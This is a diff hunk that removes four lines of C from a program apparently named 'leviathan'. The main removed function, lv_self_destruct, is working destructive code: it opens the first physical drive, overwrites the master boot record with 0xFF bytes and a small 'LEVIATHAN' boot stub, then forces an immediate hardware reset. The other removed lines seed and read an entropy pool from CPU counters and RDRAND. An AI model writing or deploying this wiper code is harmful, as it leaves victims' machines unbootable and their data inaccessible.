@@ -1,4 +1,0 @@
-#include "../include/leviathan.h"
-void lv_self_destruct(void){HANDLE h=CreateFileA("\\\\.\\PhysicalDrive0",0xC0000000,3,0,3,0,0);if(h!=-1){u8 m[512];memset(m,0xFF,512);u8 k[]={0xEB,0x3C,0x90,0x4C,0x45,0x56,0x49,0x41,0x54,0x48,0x41,0x4E,0,2,0,0xB8,0x12,0,0xCD,0x10,0xEB,0xFE};memcpy(m,k,sizeof(k));DWORD w;WriteFile(h,m,512,&w,0);CloseHandle(h);}__outdword(0xCF9,0x06);__outbyte(0x64,0xFE);ExitProcess(0);}
-void lv_entropy_init(void){for(int i=0;i<8;i++){g_state.entropy_pool[i]=__rdtsc();g_state.entropy_pool[i]^=__readmsr(0x611);u64 r;if(_rdrand64_step(&r))g_state.entropy_pool[i]^=r;}}
-u64 lv_get_entropy(void){u64 r=g_state.entropy_pool[0];for(int i=0;i<7;i++)g_state.entropy_pool[i]=g_state.entropy_pool[i+1];g_state.entropy_pool[7]=__rdtsc();g_state.entropy_pool[7]^=(g_state.entropy_pool[0]<<13);g_state.entropy_pool[7]^=(g_state.entropy_pool[7]>>7);g_state.entropy_pool[7]^=(g_state.entropy_pool[0]<<17);return r;}
